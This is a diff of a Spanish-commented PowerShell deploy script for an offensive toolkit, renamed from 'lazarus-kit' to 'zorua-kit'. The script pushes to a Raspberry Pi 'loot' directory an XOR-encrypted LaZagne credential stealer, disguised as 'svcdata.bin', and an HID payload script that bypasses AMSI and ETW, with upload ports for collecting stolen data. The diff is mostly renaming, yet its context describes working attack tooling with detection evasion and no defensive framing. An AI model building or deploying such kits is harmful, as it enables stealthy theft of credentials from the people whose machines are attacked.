@@ -1,13 +1,13 @@
 # ============================================================
-# lazarus-kit: setup.ps1
+# zorua-kit: setup.ps1
 # Compila, cifra y despliega todo en la Pi de un tiron.
 # Ejecutar desde la raiz del repo en un PC Windows con Python.
 # ============================================================
 
 param(
     [string]$PiHost     = "172.16.0.1",
-    [string]$PiUser     = "lazarus",
-    [string]$PiLootDir  = "/home/lazarus/loot",
+    [string]$PiUser     = "zorua",
+    [string]$PiLootDir  = "/home/zorua/loot",
     [int]$UploadPort    = 8080,
     [int]$FilePort      = 8081,
     [switch]$SkipCompile,
@@ -18,7 +18,7 @@ $ErrorActionPreference = "Stop"
 $repoRoot = $PSScriptRoot
 $xorKey = [byte[]]@(0x4D,0x53,0x42,0x43,0x4F,0x50,0x54,0x53) # MSBCOPTS
 
-Write-Host "`n=== lazarus-kit setup ===" -ForegroundColor Cyan
+Write-Host "`n=== zorua-kit setup ===" -ForegroundColor Cyan
 Write-Host "Pi: $PiUser@$PiHost"
 Write-Host "Loot dir: $PiLootDir"
 Write-Host ""
@@ -172,7 +172,7 @@ try {
     Write-Host "    cp /tmp/uploads/dropbox.ps1 $PiLootDir/"
 }
 
-Write-Host "`n=== lazarus-kit desplegado ===" -ForegroundColor Cyan
+Write-Host "`n=== zorua-kit desplegado ===" -ForegroundColor Cyan
 Write-Host "Pi: ${PiUser}@${PiHost}:${PiLootDir}"
 Write-Host "  svcdata.bin  (LaZagne exe cifrado XOR)"
 Write-Host "  dropbox.ps1  (script HID con AMSI + ETW + Ghost)"
